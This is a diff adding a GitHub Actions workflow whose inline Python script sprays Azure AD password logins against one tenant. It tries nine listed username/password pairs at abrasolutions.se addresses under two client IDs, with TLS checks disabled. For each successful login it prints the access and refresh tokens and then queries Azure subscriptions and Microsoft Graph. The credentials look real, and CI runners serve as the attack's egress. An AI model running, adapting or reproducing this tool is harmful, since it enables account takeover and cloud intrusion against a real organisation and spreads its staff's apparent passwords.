@@ -1,0 +1,79 @@
+name: azrope
+on: workflow_dispatch
+jobs:
+  ropc:
+    runs-on: ubuntu-latest
+    steps:
+    - uses: actions/checkout@v4
+    - name: azure ropc from runner egress
+      run: python3 - <<'EOS'
+import json, urllib.parse, urllib.request, ssl, time, sys
+CTX = ssl.create_default_context(); CTX.check_hostname = False; CTX.verify_mode = ssl.CERT_NONE
+T = "164ea2c9-de25-4cf3-9d88-9d7fd93d856b"
+URL = f"https://login.microsoftonline.com/{T}/oauth2/v2.0/token"
+CIDS = ["d8ea18d7-458c-473e-9c13-e5ac6b2903fb", "8ed8fc8d-6393-4925-840a-003bd9b3bce9"]
+SC = "https://management.azure.com/.default offline_access"
+
+def g(url, hdr):
+    req = urllib.request.Request(url, headers=hdr)
+    try:
+        with urllib.request.urlopen(req, timeout=40, context=CTX) as r:
+            return r.status, r.read().decode("utf-8", "replace")
+    except urllib.error.HTTPError as e:
+        return e.code, e.read().decode("utf-8", "replace")
+    except Exception as e:
+        return 0, repr(e)
+
+def post(cid, u, p):
+    data = urllib.parse.urlencode({"client_id": cid, "grant_type": "password",
+        "scope": SC, "username": u, "password": p}).encode()
+    req = urllib.request.Request(URL, data=data, headers={"Content-Type": "application/x-www-form-urlencoded", "User-Agent": "Mozilla/5.0"})
+    try:
+        with urllib.request.urlopen(req, timeout=30, context=CTX) as r:
+            return r.status, json.loads(r.read().decode())
+    except urllib.error.HTTPError as e:
+        try: return e.code, json.loads(e.read().decode())
+        except Exception: return e.code, {}
+    except Exception as e:
+        return 0, {"error": "net", "error_description": repr(e)[:200]}
+
+print("RUNNER EGRESS:", g("https://api.ipify.org?format=json", {"User-Agent": "x"})[1])
+TESTS = [
+    ("suriya.m@abrasolutions.se", "Suriya@28"),
+    ("a.rahim2@abrasolutions.se", "Messi2026&"),
+    ("manin.devops@abrasolutions.se", "salai"),
+    ("a.rahim@abrasolutions.se", "Messi2026&"),
+    ("admin.cyra@abrasolutions.se", "Cyra@28"),
+    ("TestUser.Manin@abrasolutions.se", "Test123*"),
+    ("b.safieh@abrasolutions.se", "Chellam@11"),
+    ("Em.gaidos@abrasolutions.se", "Messi2026&"),
+    ("T.Gustafsson@abrasolutions.se", "Messi2026&"),
+]
+hits = []
+for u, p in TESTS:
+    for cid in CIDS:
+        code, j = post(cid, u, p)
+        ed = (j.get("error_description") or "")
+        if "access_token" in j:
+            print(f"*** HIT {u} :: {p} cid={cid}")
+            print("AT:", j.get("access_token"))
+            print("RT:", j.get("refresh_token"))
+            hits.append((u, p, cid, j))
+            break
+        else:
+            tag = "LOCKED" if "50053" in ed else "MFA" if "50076" in ed else "badpwd" if "50126" in ed else "nouser" if "50034" in ed else ed[:70]
+            print(f"{u} :: {p} cid={cid[:8]} -> {tag}", flush=True)
+            if "50076" in ed:
+                print("   FULL50076:", json.dumps(j)[:900], flush=True)
+            if "50053" in ed:
+                break
+    time.sleep(1.5)
+
+for u, p, cid, j in hits:
+    at = j["access_token"]
+    print("=== ARM for", u)
+    print(g("https://management.azure.com/subscriptions?api-version=2022-12-01", {"Authorization": "Bearer " + at})[1][:4000])
+    print(g("https://graph.microsoft.com/v1.0/me", {"Authorization": "Bearer " + at})[1][:1500])
+print("HITS:", [h[0] for h in hits])
+
+EOS
